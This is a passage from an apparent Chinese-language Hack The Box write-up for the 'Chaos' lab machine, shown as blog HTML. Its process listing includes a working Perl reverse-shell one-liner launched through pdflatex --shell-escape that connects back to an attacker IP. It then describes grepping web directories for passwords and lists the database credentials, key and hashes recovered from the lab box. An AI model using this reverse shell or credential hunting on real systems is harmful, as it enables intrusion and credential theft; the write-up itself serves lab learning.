/usr/bin/perl /usr/share/webmin/miniserv.pl /etc/webmin/miniserv.conf</span><br><span class="line"><span class="attribute">root</span>      <span class="number">1392</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">3</span>  <span class="number">40636</span>  <span class="number">3876</span> ?        Ss   <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span> /usr/lib/postfix/sbin/master -w</span><br><span class="line"><span class="attribute">postfix</span>   <span class="number">1399</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">5</span>  <span class="number">41020</span>  <span class="number">5164</span> ?        S    <span class="number">13</span>:<span class="number">26</span>   <span class="number">0</span>:<span class="number">00</span> qmgr -l -t unix -u</span><br><span class="line"><span class="attribute">www</span>-data  <span class="number">1746</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">3</span>.<span class="number">0</span> <span class="number">229068</span> <span class="number">30520</span> ?        S    <span class="number">13</span>:<span class="number">28</span>   <span class="number">0</span>:<span class="number">00</span> /usr/sbin/apache2 -k start</span><br><span class="line"><span class="attribute">www</span>-data  <span class="number">1840</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">3</span>.<span class="number">0</span> <span class="number">229060</span> <span class="number">30400</span> ?        S    <span class="number">13</span>:<span class="number">37</span>   <span class="number">0</span>:<span class="number">00</span> /usr/sbin/apache2 -k start</span><br><span class="line"><span class="attribute">www</span>-data  <span class="number">1925</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">3</span>.<span class="number">6</span> <span class="number">231212</span> <span class="number">36372</span> ?        S    <span class="number">13</span>:<span class="number">40</span>   <span class="number">0</span>:<span class="number">00</span> /usr/sbin/apache2 -k start</span><br><span class="line"><span class="attribute">www</span>-data  <span class="number">2025</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">3</span>.<span class="number">2</span> <span class="number">231112</span> <span class="number">32604</span> ?        S    <span class="number">13</span>:<span class="number">49</span>   <span class="number">0</span>:<span class="number">00</span> /usr/sbin/apache2 -k start</span><br><span class="line"><span class="attribute">www</span>-data  <span class="number">2109</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">3</span>.<span class="number">4</span> <span class="number">228952</span> <span class="number">34320</span> ?        S    <span class="number">13</span>:<span class="number">52</span>   <span class="number">0</span>:<span class="number">00</span> /usr/sbin/apache2 -k start</span><br><span class="line"><span class="attribute">www</span>-data  <span class="number">2266</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">1</span>.<span class="number">4</span> <span class="number">228072</span> <span class="number">14232</span> ?        S    <span class="number">14</span>:<span class="number">09</span>   <span class="number">0</span>:<span class="number">00</span> /usr/sbin/apache2 -k start</span><br><span class="line"><span class="attribute">www</span>-data  <span class="number">2268</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">1</span>.<span class="number">3</span> <span class="number">228072</span> <span class="number">14128</span> ?        S    <span class="number">14</span>:<span class="number">09</span>   <span class="number">0</span>:<span class="number">00</span> /usr/sbin/apache2 -k start</span><br><span class="line"><span class="attribute">www</span>-data  <span class="number">2270</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">1</span>.<span class="number">8</span> <span class="number">228136</span> <span class="number">18944</span> ?        S    <span class="number">14</span>:<span class="number">09</span>   <span class="number">0</span>:<span class="number">00</span> /usr/sbin/apache2 -k start</span><br><span class="line"><span class="attribute">www</span>-data  <span class="number">2271</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">1</span>.<span class="number">3</span> <span class="number">227740</span> <span class="number">13664</span> ?        S    <span class="number">14</span>:<span class="number">09</span>   <span class="number">0</span>:<span class="number">00</span> /usr/sbin/apache2 -k start</span><br><span class="line"><span class="attribute">root</span>      <span class="number">2375</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">0</span>      <span class="number">0</span>     <span class="number">0</span> ?        I    <span class="number">14</span>:<span class="number">28</span>   <span class="number">0</span>:<span class="number">00</span><span class="meta"> [kworker/u2:0-events_power_efficient]</span></span><br><span class="line"><span class="attribute">postfix</span>   <span class="number">2615</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">5</span>  <span class="number">40972</span>  <span class="number">5116</span> ?        S    <span class="number">15</span>:<span class="number">06</span>   <span class="number">0</span>:<span class="number">00</span> pickup -l -t unix -u -c</span><br><span class="line"><span class="attribute">www</span>-data  <span class="number">2616</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">0</span>   <span class="number">2560</span>   <span class="number">812</span> ?        S    <span class="number">15</span>:<span class="number">07</span>   <span class="number">0</span>:<span class="number">00</span> sh -c cd /var/www/main/J00_w1ll_f1Nd_n07H1n9_H3r3/compile/ &amp;&amp; /usr/bin/pdflatex --shell-escape <span class="number">9</span>d75878ba763dc4446a131520284509b.tex</span><br><span class="line"><span class="attribute">www</span>-data  <span class="number">2617</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">2</span>.<span class="number">0</span> <span class="number">107692</span> <span class="number">20432</span> ?        S    <span class="number">15</span>:<span class="number">07</span>   <span class="number">0</span>:<span class="number">00</span> /usr/bin/pdflatex --shell-escape <span class="number">9</span>d75878ba763dc4446a131520284509b.tex</span><br><span class="line"><span class="attribute">www</span>-data  <span class="number">2618</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">0</span>   <span class="number">2560</span>   <span class="number">816</span> ?        S    <span class="number">15</span>:<span class="number">07</span>   <span class="number">0</span>:<span class="number">00</span> sh -c perl -e &#x27;use Socket;$i=<span class="string">&quot;10.10.14.107&quot;</span>;$p=<span class="number">2145</span>;socket(S,PF_INET,SOCK_STREAM,getprotobyname(<span class="string">&quot;tcp&quot;</span>));if(connect(S,sockaddr_in($p,inet_aton($i))))&#123;open(STDIN,<span class="string">&quot;&gt;&amp;S&quot;</span>);open(STDOUT,<span class="string">&quot;&gt;&amp;S&quot;</span>);open(STDERR,<span class="string">&quot;&gt;&amp;S&quot;</span>);exec(<span class="string">&quot;/bin/sh -i&quot;</span>);&#125;;&#x27;</span><br><span class="line"><span class="attribute">www</span>-data  <span class="number">2619</span>  <span class="number">0</span>.<span class="number">0</span>  <span class="number">0</span>.<span class="number">0</span>   <span class="number">2560</span>   <span class="number">812</span> ?        S    <span class="number">15</span>:<span class="number">07</span>   <span class="number">0</span>:<span class="number">00</span> /bin/sh -i</span><br><span class="line"><span class="attribute">root</span>      <span class="number">2702</span>  <span class="number">1</span>.<span class="number">9</span>  <span class="number">0</span>.<span class="number">0</span>      <span class="number">0</span>     <span class="number">0</span> ?        Z    <span class="number">15</span>:<span class="number">09</span>   <span class="number">0</span>:<span class="number">00</span><span class="meta"> [/usr/share/webm] &lt;defunct&gt;</span></span><br><span class="line"><span class="meta">www-data  2725  0.0  0.2  15984  2700 ?        R    15:09   0:00 ps aux</span></span><br></pre></td></tr></table></figure>
+
+<p><strong>计划任务</strong> no crontab for www-data、 no crontab for ayush<br><strong>配置</strong> www-data无sudo权限, ayush无sudo权限<br><strong>文件</strong><br>1.其他用户账号中可读文件<code>find /home -perm -004 -type f 2&gt;/dev/null</code>, <strong>无文件</strong><br>2. 查看web服务目录下文件的硬编码<code>grep -ri &quot;pass&quot; /var/www/</code><br>在<strong>wp-config.php</strong>文件中找到mysql数据库账号密码: <strong>roundcube &#x2F; inner[OnCag8</strong>, ****<br>在**&#x2F;var&#x2F;www&#x2F;roundcube&#x2F;config<strong>目录找到config.inc.php文件中硬编码信息: des_key:<strong>ZcDl5ZmsXAPnaqyxJYVRT9C3</strong>、mysql: <strong>roundcube:inner%5BOnCag8</strong>、mysql_db:<strong>roundcubemail</strong><br><strong>mysql</strong> 利用上一步找的mysql账号密码进入mysql, 查找对应的数据, 在roundcubemail库的rc_users表中找到</strong>ayush<strong>账号的客户端哈希值</strong>RtiFliMyCQJHsnsS** 在wp库的wp_users中找到human的账号<br><img src="/HTB-linux-chaos/HTB_linux_chaos_mysql_rcusers.png" alt="rc_users"><br><img src="/HTB-linux-chaos/HTB_linux_chaos_mysql_wpusers.png" alt="wp_users"></p>
+<p>这些信息利用到一半都断掉了, 不知道是思路不对还是有些技术不懂, 暂不深入考究.</p>
+
+    </div>
+
+    
+    
+    
+
+    <footer class="post-footer">
+          <div class="post-tags">
+              <a href="/tags/privilege-escalation/" rel="tag"># privilege_escalation</a>
+              <a href="/tags/wordpress/" rel="tag"># wordpress</a>
+              <a href="/tags/email/" rel="tag"># email</a>
+              <a href="/tags/decrypt/" rel="tag"># decrypt</a>
+              <a href="/tags/latex/" rel="tag"># latex</a>
+              <a href="/tags/rbash/" rel="tag"># rbash</a>
+              <a href="/tags/firefox-decrypt/" rel="tag"># firefox_decrypt</a>
+          </div>
+
+        
+
+          <div class="post-nav">
+            <div class="post-nav-item">
+                <a href="/HTB-linux-Help.html" rel="prev" title="HTB_linux_Help">
+                  <i class="fa fa-angle-left"></i> HTB_linux_Help
+                </a>
+            </div>
+            <div class="post-nav-item">
+                <a href="/HTB-windows-querier.html" rel="next" title="HTB-Windows-Querier">
+                  HTB-Windows-Querier <i class="fa fa-angle-right"></i>
+                </a>
+            </div>
+          </div>
+    </footer>
+  </article>
+</div>
+
+
+
+
+
+
+    <div class="comments utterances-container"></div>
+</div>
+  </main>
+
+  <footer class="footer">
+    <div class="footer-inner">
+
+  <div class="copyright">
+    &copy; 2017 – 
+    <span itemprop="copyrightYear">2026</span>
+    <span class="with-love">
+      <i class="fa fa-heart"></i>
+    </span>
+    <span class="author" itemprop="copyrightHolder">owefsad</span>
+  </div>
+
+    </div>
+  </footer>
+
+  
+  <div class="toggle sidebar-toggle" role="button">
+    <span class="toggle-line"></span>
+    <span class="toggle-line"></span>
+    <span class="toggle-line"></span>
+  </div>
+  <div class="sidebar-dimmer"></div>
+  <div class="back-to-top" role="button" aria-label="返回顶部">
+    <i class="fa fa-arrow-up fa-lg"></i>
+    <span>0%</span>
+  </div>
+  <div class="reading-progress-bar"></div>
+
+<noscript>
+  <div class="noscript-warning">Theme NexT works best with JavaScript enabled</div>
+</noscript>
+<script class="next-config" data-name="utterances" type="application/json">{"enable":true,"repo":"owefsad/blog-comments","issue_term":"pathname","theme":"preferred-color-scheme"}</script>
+<script src="/js/third-party/comments/utterances.js" defer></script>
+<button id="theme-toggle" class="theme-toggle" type="button" aria-label="切换深色模式" aria-pressed="false">
+  <svg class="tt-sun" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" aria-hidden="true">
+    <circle cx="12" cy="12" r="4.2"/>
+    <path d="M12 2.6v2.2M12 19.2v2.2M2.6 12h2.2M19.2 12h2.2M5.1 5.1l1.6 1.6M17.3 17.3l1.6 1.6M18.9 5.1l-1.6 1.6M6.7 17.3l-1.6 1.6"/>
+  </svg>
+  <svg class="tt-moon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+    <path d="M20.8 13.2A8.6 8.6 0 1 1 10.8 3.2a6.7 6.7 0 0 0 10 10z"/>
+  </svg>
+</button>
+<script class="theme-toggle-script">
+  (function () {
+    var root = document.documentElement;
+    var btn = document.getElementById('theme-toggle');
+    if (!btn) return;
+
+    function apply(mode) {
+      root.setAttribute('data-theme', mode);
+      root.style.colorScheme = mode;
+      btn.setAttribute('aria-pressed', mode === 'dark' ? 'true' : 'false');
+      btn.setAttribute('aria-label', mode === 'dark' ? '切换到浅色模式' : '切换到深色模式');
+    }
+
+    btn.addEventListener('click', function () {
+      var next = root.getAttribute('data-theme') === 'dark' ? 'light' : 'dark';
+      try { localStorage.setItem('site-theme', next); } catch (e) {}
+      apply(next);
+    });
+
+    var media = window.matchMedia('(prefers-color-scheme: dark)');
+    var onChange = function (e) {
+      var stored = null;
+      try { stored = localStorage.getItem('site-theme'); } catch (err) {}
+      if (!stored) apply(e.matches ? 'dark' : 'light');
+    };
+    if (media.addEventListener) media.addEventListener('change', onChange);
+    else if (media.addListener) media.addListener(onChange);
+  })();
+</script>
+
+</body>
+</html>
